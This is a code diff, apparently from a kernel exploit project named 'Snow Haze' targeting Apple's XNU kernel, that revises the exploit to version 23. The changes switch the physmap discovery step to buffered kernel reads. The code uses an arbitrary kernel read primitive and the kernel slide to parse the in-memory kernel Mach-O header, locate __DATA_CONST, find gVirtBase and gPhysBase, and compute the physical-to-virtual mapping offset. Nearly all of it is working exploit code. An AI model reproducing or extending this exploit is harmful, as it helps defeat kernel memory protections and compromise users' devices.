@@ -382,59 +382,99 @@ static int discover_physmap(void) {
     /* ==== Strategy 2: Parse kernel MachO header for __DATA_CONST ====
      * gVirtBase/gPhysBase are SECURITY_READ_ONLY_LATE variables,
      * stored in __DATA_CONST — NOT in __DATA/__BSS/__COMMON.
-     * The DATA/BSS scan will never find them. */
+     * Buffered: read header+commands in 4KB chunks (~2 reads for typical kernel). */
 
     uint64_t dc_va = 0, dc_size = 0;
     uint64_t mh_addr = KC_KERNEL_VA + g_kernel_slide_ext;
-    uint64_t mh_w0 = shim_kread64(mh_addr);
-    uint32_t mh_magic = (uint32_t)(mh_w0 & 0xFFFFFFFF);
 
-    if (mh_magic == 0xFEEDFACF) {
-        uint64_t mh_w2 = shim_kread64(mh_addr + 16);
-        uint32_t ncmds = (uint32_t)(mh_w2 & 0xFFFFFFFF);
-        snow_log("[shim] kernel MachO: ncmds=%u", ncmds);
+    #define MH_BUF_SZ 4096
+    uint8_t mh_buf[MH_BUF_SZ];
+    uint32_t mh_buf_off = 0, mh_buf_len = 0;
 
-        uint64_t cmd_off = mh_addr + 32;
-        for (uint32_t c = 0; c < ncmds && c < 80; c++) {
-            uint64_t cw0 = shim_kread64(cmd_off);
-            uint32_t cmd_type = (uint32_t)(cw0 & 0xFFFFFFFF);
-            uint32_t cmd_size = (uint32_t)(cw0 >> 32);
-            if (cmd_size < 8) break;
+    if (shim_kreadbuf(mh_addr, mh_buf, 32) != 0) {
+        snow_log("[shim] kernel MachO: cannot read header at %llx",
+                 (unsigned long long)mh_addr);
+        goto s2_done;
+    }
 
-            if (cmd_type == 0x19 && cmd_size >= 72) {
-                uint64_t seg_name0 = shim_kread64(cmd_off + 8);
-                /* "__DATA_C" in little-endian = 0x435F415441445F5F */
-                if (seg_name0 == 0x435F415441445F5FULL) {
-                    uint64_t seg_name1 = shim_kread64(cmd_off + 16);
-                    /* "ONST\0\0\0\0" = 0x000000005453_4E4F */
-                    if ((seg_name1 & 0xFFFFFFFFULL) == 0x54534E4FULL) {
-                        dc_va = shim_kread64(cmd_off + 24);
-                        dc_size = shim_kread64(cmd_off + 32);
-                        snow_log("[shim] __DATA_CONST: va=%llx size=%llx (%llu KB)",
-                                 (unsigned long long)dc_va,
-                                 (unsigned long long)dc_size,
-                                 (unsigned long long)(dc_size / 1024));
-                    }
-                }
-                /* Also log other segments for diagnostics */
-                if (!dc_va) {
-                    char name[17] = {0};
-                    uint64_t n0 = shim_kread64(cmd_off + 8);
-                    uint64_t n1 = shim_kread64(cmd_off + 16);
-                    memcpy(name, &n0, 8);
-                    memcpy(name + 8, &n1, 8);
-                    uint64_t va = shim_kread64(cmd_off + 24);
-                    uint64_t sz = shim_kread64(cmd_off + 32);
-                    snow_log("[shim]   seg[%u]: %.16s va=%llx sz=%llx",
-                             c, name, (unsigned long long)va, (unsigned long long)sz);
-                }
-            }
-            cmd_off += cmd_size;
-        }
-    } else {
+    uint32_t mh_magic;
+    memcpy(&mh_magic, mh_buf, 4);
+    if (mh_magic != 0xFEEDFACF) {
         snow_log("[shim] kernel MachO: unexpected magic %08x at %llx",
                  mh_magic, (unsigned long long)mh_addr);
+        goto s2_done;
     }
+
+    uint32_t ncmds, sizeofcmds;
+    memcpy(&ncmds, mh_buf + 16, 4);
+    memcpy(&sizeofcmds, mh_buf + 20, 4);
+    snow_log("[shim] kernel MachO: ncmds=%u sizeofcmds=%u", ncmds, sizeofcmds);
+
+    {
+        uint64_t cmds_base = mh_addr + 32;
+        uint32_t pos = 0;
+
+        if (sizeofcmds <= MH_BUF_SZ) {
+            if (shim_kreadbuf(cmds_base, mh_buf, sizeofcmds) == 0) {
+                mh_buf_off = 0;
+                mh_buf_len = sizeofcmds;
+            }
+        } else {
+            uint32_t chunk = MH_BUF_SZ < sizeofcmds ? MH_BUF_SZ : sizeofcmds;
+            if (shim_kreadbuf(cmds_base, mh_buf, chunk) == 0) {
+                mh_buf_off = 0;
+                mh_buf_len = chunk;
+            }
+        }
+
+        for (uint32_t c = 0; c < ncmds && c < 80 && pos < sizeofcmds; c++) {
+            if (pos < mh_buf_off || pos + 8 > mh_buf_off + mh_buf_len) {
+                uint32_t remain = sizeofcmds - pos;
+                uint32_t chunk = remain < MH_BUF_SZ ? remain : MH_BUF_SZ;
+                if (shim_kreadbuf(cmds_base + pos, mh_buf, chunk) != 0) break;
+                mh_buf_off = pos;
+                mh_buf_len = chunk;
+            }
+
+            uint8_t *p = mh_buf + (pos - mh_buf_off);
+            uint32_t cmd_type, cmd_size;
+            memcpy(&cmd_type, p, 4);
+            memcpy(&cmd_size, p + 4, 4);
+            if (cmd_size < 8 || cmd_size > sizeofcmds - pos) break;
+
+            if (cmd_type == 0x19 && cmd_size >= 72) {
+                if (pos + 40 > mh_buf_off + mh_buf_len) {
+                    uint32_t remain = sizeofcmds - pos;
+                    uint32_t chunk = remain < MH_BUF_SZ ? remain : MH_BUF_SZ;
+                    if (shim_kreadbuf(cmds_base + pos, mh_buf, chunk) != 0) break;
+                    mh_buf_off = pos;
+                    mh_buf_len = chunk;
+                    p = mh_buf;
+                }
+
+                char seg_name[17] = {0};
+                memcpy(seg_name, p + 8, 16);
+
+                uint64_t seg_va, seg_sz;
+                memcpy(&seg_va, p + 24, 8);
+                memcpy(&seg_sz, p + 32, 8);
+
+                if (memcmp(seg_name, "__DATA_CONST", 12) == 0 && seg_name[12] == '\0') {
+                    dc_va = seg_va;
+                    dc_size = seg_sz;
+                    snow_log("[shim] __DATA_CONST: va=%llx size=%llx (%llu KB)",
+                             (unsigned long long)dc_va,
+                             (unsigned long long)dc_size,
+                             (unsigned long long)(dc_size / 1024));
+                } else if (!dc_va) {
+                    snow_log("[shim]   seg[%u]: %.16s va=%llx sz=%llx",
+                             c, seg_name, (unsigned long long)seg_va, (unsigned long long)seg_sz);
+                }
+            }
+            pos += cmd_size;
+        }
+    }
+    s2_done: ;
 
     /* ==== Strategy 2a: Scan __DATA_CONST for gVirtBase/gPhysBase ==== */
     uint64_t best_virt = 0, best_phys = 0;
@@ -569,7 +609,8 @@ static int discover_physmap(void) {
     }
 
     if (!best_virt) {
-        snow_log("[shim] FAIL: gVirtBase/gPhysBase not found in any scanned region");
+        snow_log("[shim] FAIL: no strategy found gVirtBase/gPhysBase");
+        snow_log("[shim] reads used: %u / %u", g_kread_count, g_kread_limit);
         snow_log("[shim] cpu_ttep = %llx (available for direct use)",
                  (unsigned long long)g_kernel_ttep);
         return -1;
@@ -578,9 +619,11 @@ static int discover_physmap(void) {
 physmap_found:
 
     g_physmap_offset = best_virt - best_phys;
+    snow_log("[shim] === RESULT ===");
     snow_log("[shim] gVirtBase=%llx gPhysBase=%llx",
              (unsigned long long)best_virt, (unsigned long long)best_phys);
     snow_log("[shim] physmap_offset = %llx", (unsigned long long)g_physmap_offset);
+    snow_log("[shim] reads used: %u / %u", g_kread_count, g_kread_limit);
     snow_log("[shim] phystokv(ttep) = %llx (not verified — SPTM may unmap PT pages)",
              (unsigned long long)(ttep_pa + g_physmap_offset));
 
@@ -625,7 +668,7 @@ static int g_exploit_done = 0;
 
 int snow_run_exploit(void) {
     snow_log("========================================");
-    snow_log("Snow Haze — Kernel Exploit (v22)");
+    snow_log("Snow Haze — Kernel Exploit (v23)");
     snow_log("========================================");
 
     if (g_exploit_done) {
